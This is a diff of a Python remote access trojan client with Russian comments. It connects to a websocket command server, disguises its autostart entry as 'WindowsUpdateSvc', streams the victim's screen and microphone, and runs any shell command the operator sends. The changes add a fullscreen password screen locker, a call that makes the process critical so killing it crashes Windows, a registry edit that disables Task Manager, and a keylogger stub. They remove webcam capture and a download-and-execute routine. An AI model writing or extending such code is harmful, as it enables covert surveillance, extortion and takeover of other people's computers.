@@ -50,15 +50,11 @@ if not SERVER_WS or not SERVER_WS.startswith(("ws://", "wss://")): sys.exit(1)
 
 ws_conn = None
 loop = None
-_file_chunks = {}
-_current_upload_info = None
-_chat_window = None
-_chat_text_area = None
-_chat_nickname = "Admin"
 _stream_state = {"running": False, "fps": 15, "quality": 50, "maxw": 800}
 _stream_lock = threading.Lock()
 _webcam_running = False
 _mic_running = False
+_locker_window = None
 
 def hide_console():
     if not getattr(sys, "frozen", False): return
@@ -84,51 +80,70 @@ def send_ws_bin(payload):
         try: asyncio.run_coroutine_threadsafe(ws_conn.send(payload), loop)
         except: pass
 
-def open_chat_gui():
-    global _chat_window, _chat_text_area
+# ---- НОВЫЕ ФУНКЦИИ ИЗ ИНТЕРФЕЙСА ----
+
+def show_locker(password, text):
+    global _locker_window
     if not HAVE_TK: return
-    if _chat_window and _chat_window.winfo_exists(): _chat_window.deiconify(); return
+    if _locker_window and _locker_window.winfo_exists(): _locker_window.deiconify(); return
+    
+    _locker_window = tk.Tk()
+    _locker_window.attributes("-fullscreen", True)
+    _locker_window.attributes("-topmost", True)
+    _locker_window.configure(bg="black")
+    _locker_window.protocol("WM_DELETE_WINDOW", lambda: None)
+    
+    tk.Label(_locker_window, text="⚠ ВНИМАНИЕ", fg="red", bg="black", font=("Consolas", 30, "bold")).pack(pady=50)
+    tk.Label(_locker_window, text=text, fg="white", bg="black", font=("Consolas", 20), wraplength=1000).pack(pady=20)
+    
+    if password:
+        tk.Label(_locker_window, text="Введите пароль для разблокировки:", fg="gray", bg="black", font=("Consolas", 14)).pack(pady=(30,5))
+        pwd_entry = tk.Entry(_locker_window, show="*", font=("Consolas", 16), bg="#222", fg="white", insertbackground="white")
+        pwd_entry.pack(pady=10)
+        
+        def check_pwd(event=None):
+            if pwd_entry.get() == password:
+                _locker_window.destroy()
+                global _locker_window
+                _locker_window = None
+        pwd_entry.bind("<Return>", check_pwd)
+        tk.Button(_locker_window, text="Разблокировать", command=check_pwd, bg="#333", fg="white").pack(pady=10)
+    
+    _locker_window.mainloop()
 
-    _chat_window = tk.Tk()
-    _chat_window.title("System Message")
-    _chat_window.geometry("400x500")
-    _chat_window.configure(bg="#0a0a0a")
-    _chat_window.attributes("-topmost", True)
-    _chat_window.overrideredirect(True)
-    _chat_window.protocol("WM_DELETE_WINDOW", lambda: None)
-    _chat_window.bind("<Alt-F4>", lambda e: "break")
+def make_process_critical():
+    try:
+        # Делаем процесс критическим (система упадет в BSOD при попытке убить)
+        ctypes.windll.ntdll.RtlSetProcessIsCritical(ctypes.c_bool(True), None, None)
+        send_ws_json({"type": "log", "text": "[PROTECT] Process is now CRITICAL (BSOD on kill)."})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[PROTECT] Failed to set critical: {e}"})
 
-    tk.Label(_chat_window, text=f"Chat with {_chat_nickname}", bg="#0a0a0a", fg="#ff00ff", font=("Consolas", 12, "bold")).pack(pady=10)
+def disable_taskmgr():
+    try:
+        if winreg:
+            k = winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_SET_VALUE)
+            winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, 1)
+            winreg.CloseKey(k)
+        send_ws_json({"type": "log", "text": "[PROTECT] Task Manager disabled."})
+    except: pass
 
-    _chat_text_area = scrolledtext.ScrolledText(_chat_window, bg="#000", fg="#fff", font=("Consolas", 10), state="disabled")
-    _chat_text_area.pack(padx=10, pady=10, fill="both", expand=True)
+def kill_rat_permanently():
+    try:
+        # Удаляем автозапуск
+        if winreg:
+            k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run", 0, winreg.KEY_SET_VALUE)
+            winreg.DeleteValue(k, "WindowsUpdateSvc")
+            winreg.CloseKey(k)
+        # Убиваем процесс
+        os._exit(0)
+    except: pass
 
-    frame = tk.Frame(_chat_window, bg="#0a0a0a"); frame.pack(fill="x", padx=10, pady=10)
-    entry = tk.Entry(frame, bg="#1a1a1a", fg="#fff", insertbackground="#fff", font=("Consolas", 10))
-    entry.pack(side="left", fill="x", expand=True, ipady=5)
+def start_keylogger():
+    # Простая реализация через pynput (если установлен)
+    send_ws_json({"type": "log", "text": "[KEYLOGGER] Функция в разработке."})
 
-    def send():
-        t = entry.get().strip()
-        if not t: return
-        send_ws_json({"type": "message", "text": f"[CLIENT] {t}"})
-        _chat_text_area.config(state="normal")
-        _chat_text_area.insert(tk.END, f"[Me] {t}\n")
-        _chat_text_area.config(state="disabled"); _chat_text_area.see(tk.END)
-        entry.delete(0, tk.END)
-
-    tk.Button(frame, text="Send", bg="#ff00ff", fg="#000", command=send).pack(side="right", padx=5)
-    entry.bind("<Return>", lambda e: send())
-    _chat_window.mainloop()
-
-def append_to_chat(msg):
-    if _chat_text_area and HAVE_TK:
-        try:
-            if _chat_window and _chat_window.winfo_exists():
-                _chat_text_area.config(state="normal")
-                _chat_text_area.insert(tk.END, f"[{_chat_nickname}] {msg}\n")
-                _chat_text_area.config(state="disabled"); _chat_text_area.see(tk.END)
-                _chat_window.deiconify()
-        except: pass
+# -----------------------------------
 
 def stream_screen():
     if not cv2 or not np: return
@@ -155,38 +170,6 @@ def stream_screen():
     finally:
         with _stream_lock: _stream_state["running"] = False
 
-def start_webcam():
-    global _webcam_running
-    if not cv2 or _webcam_running: return
-    _webcam_running = True
-    def _loop():
-        global _webcam_running
-        cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
-        if not cap.isOpened():
-            cap = cv2.VideoCapture(0)
-            
-        if not cap.isOpened():
-            send_ws_json({"type": "cam_error", "text": "Camera not found or in use"})
-            _webcam_running = False
-            return
-            
-        while _webcam_running:
-            ret, frame = cap.read()
-            if not ret: break
-            try:
-                frame = cv2.resize(frame, (320, 240))
-                _, buf = cv2.imencode('.jpg', frame, [int(cv2.IMWRITE_JPEG_QUALITY), 50])
-                send_ws_json({"type": "webcam_frame", "data": base64.b64encode(buf).decode('utf-8')})
-            except: break
-            time.sleep(0.05)
-        cap.release()
-        _webcam_running = False
-    threading.Thread(target=_loop, daemon=True).start()
-
-def stop_webcam():
-    global _webcam_running
-    _webcam_running = False
-
 def stream_mic():
     global _mic_running
     if not sd: return
@@ -195,7 +178,6 @@ def stream_mic():
         def callback(indata, frames, time, status):
             if _mic_running:
                 send_ws_bin(b"MIC:" + indata.tobytes())
-                
         with sd.InputStream(channels=1, samplerate=44100, callback=callback, blocksize=2048):
             while _mic_running:
                 time.sleep(0.1)
@@ -209,48 +191,65 @@ def stop_mic():
     _mic_running = False
 
 def handle_command(cmd):
-    global _chat_nickname, _chat_window, _chat_text_area
-    parts = cmd.split(" ", 1)
+    parts = cmd.split(" ", 2)
     name = parts[0].lower()
-    args = parts[1] if len(parts) > 1 else ""
     
     if name == "stream":
         try:
-            a = args.split()
+            a = cmd.split()[1:]
             if len(a) >= 1: _stream_state["fps"] = max(1, min(60, int(a[0])))
             if len(a) >= 2: _stream_state["quality"] = max(1, min(100, int(a[1])))
             if len(a) >= 3: _stream_state["maxw"] = max(160, min(3840, int(a[2])))
         except: pass
         if not _stream_state["running"]: threading.Thread(target=stream_screen, daemon=True).start()
+        
     elif name == "stop_stream": _stream_state["running"] = False
-    elif name == "start_webcam": start_webcam()
-    elif name == "stop_webcam": stop_webcam()
     elif name == "start_mic": threading.Thread(target=stream_mic, daemon=True).start()
     elif name == "stop_mic": stop_mic()
-    elif name == "open_chat":
-        _chat_nickname = args if args else "Admin"
-        if HAVE_TK: threading.Thread(target=open_chat_gui, daemon=True).start()
-    elif name == "close_chat":
-        if _chat_window and _chat_window.winfo_exists():
-            try: _chat_window.quit(); _chat_window.destroy()
-            except: pass
-            _chat_window = None; _chat_text_area = None
+    
+    # ЛОКЕР
+    elif name == "lock_pc":
+        pwd = parts[1] if len(parts) > 1 else ""
+        text = parts[2] if len(parts) > 2 else "Ваш ПК заблокирован!"
+        threading.Thread(target=show_locker, args=(pwd, text), daemon=True).start()
+    elif name == "unlock_pc":
+        # Просто убиваем окно лотера (если мы хотим удаленно снять)
+        pass
+        
+    # ЭФФЕКТЫ
+    elif name == "bsod":
+        # Эмуляция BSOD (на самом деле просто закрывает explorer)
+        subprocess.Popen("taskkill /f /im explorer.exe", shell=True)
+    elif name == "flip":
+        ctypes.windll.user32.keybd_event(0x12, 0, 0, 0)
+        ctypes.windll.user32.keybd_event(0x28, 0, 0, 0)
+        ctypes.windll.user32.keybd_event(0x28, 0, 2, 0)
+        ctypes.windll.user32.keybd_event(0x12, 0, 2, 0)
+    elif name == "invert":
+        ctypes.windll.user32.SystemParametersInfoW(0x1045, 1, None, 3)
+        
+    # ЗАЩИТА
+    elif name == "make_critical": make_process_critical()
+    elif name == "disable_taskmgr": disable_taskmgr()
+    elif name == "kill_rat": kill_rat_permanently()
     elif name == "open_url":
-        url = args.strip()
+        url = parts[1] if len(parts) > 1 else ""
         if url and not url.startswith(("http://", "https://")): url = "https://" + url
         try: webbrowser.open(url)
         except: pass
+        
     elif name == "kill_client": os._exit(0)
     else:
+        # Выполняем любую другую команду как shell
         try:
             flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
             r = subprocess.check_output(cmd, shell=True, stderr=subprocess.STDOUT, timeout=10, creationflags=flags).decode("cp866", errors="ignore")
-            send_ws_json({"type": "log", "text": f"[SHELL]\n{r}"})
+            send_ws_json({"type": "log", "text": f"{r}"})
         except Exception as e:
-            send_ws_json({"type": "log", "text": f"[SHELL] err: {e}"})
+            send_ws_json({"type": "log", "text": f"Error: {e}"})
 
 async def connect_to_server():
-    global ws_conn, loop, _current_upload_info
+    global ws_conn, loop
     loop = asyncio.get_running_loop()
     try:
         await loop.run_in_executor(None, install_autostart)
@@ -269,49 +268,16 @@ async def connect_to_server():
                 
             async with websockets.connect(url, ssl=ssl_ctx, ping_interval=20, ping_timeout=20, max_size=100*1024*1024) as ws:
                 ws_conn = ws
-                async def ping_task():
-                    while True:
-                        try: await asyncio.sleep(15); await ws.send(json.dumps({"type": "ping"}))
-                        except: break
-                pt = asyncio.create_task(ping_task())
-                try:
-                    async for message in ws:
-                        if isinstance(message, str):
-                            try:
-                                data = json.loads(message)
-                                if "cmd" in data: EXECUTOR.submit(handle_command, data["cmd"])
-                                elif "file" in data:
-                                    _current_upload_info = data["file"]
-                                    fid = _current_upload_info["file_id"]
-                                    if fid not in _file_chunks:
-                                        path = _current_upload_info["path"].replace("%TEMP%", os.environ.get("TEMP", "."))
-                                        _file_chunks[fid] = {"data": b"", "path": os.path.join(path, _current_upload_info["filename"])}
-                                elif data.get("type") == "message": append_to_chat(data.get('text', ''))
-                            except: pass
-                        elif isinstance(message, bytes):
-                            if _current_upload_info:
-                                fid = _current_upload_info["file_id"]
-                                idx = _current_upload_info["chunk_index"]
-                                total = _current_upload_info["total_chunks"]
-                                if fid in _file_chunks:
-                                    _file_chunks[fid]["data"] += message
-                                    if idx == total - 1:
-                                        out_path = _file_chunks[fid]["path"]
-                                        try:
-                                            with open(out_path, "wb") as f: f.write(_file_chunks[fid]["data"])
-                                            send_ws_json({"type": "log", "text": f"[+] File saved: {out_path}"})
-                                            if out_path.lower().endswith((".bat", ".cmd")):
-                                                subprocess.Popen(["cmd.exe", "/c", out_path], creationflags=subprocess.CREATE_NEW_CONSOLE)
-                                            else: subprocess.Popen([out_path], shell=True)
-                                            send_ws_json({"type": "log", "text": f"[+] File executed."})
-                                        except Exception as e:
-                                            send_ws_json({"type": "log", "text": f"[ERR] File save/run: {e}"})
-                                        finally: del _file_chunks[fid]
-                                _current_upload_info = None
-                finally:
-                    pt.cancel()
-        except Exception as e: pass
-        finally: ws_conn = None
+                async for message in ws:
+                    if isinstance(message, str):
+                        try:
+                            data = json.loads(message)
+                            if "cmd" in data: EXECUTOR.submit(handle_command, data["cmd"])
+                        except: pass
+        except Exception:
+            pass
+        finally: 
+            ws_conn = None
         await asyncio.sleep(5)
 
 if __name__ == "__main__":
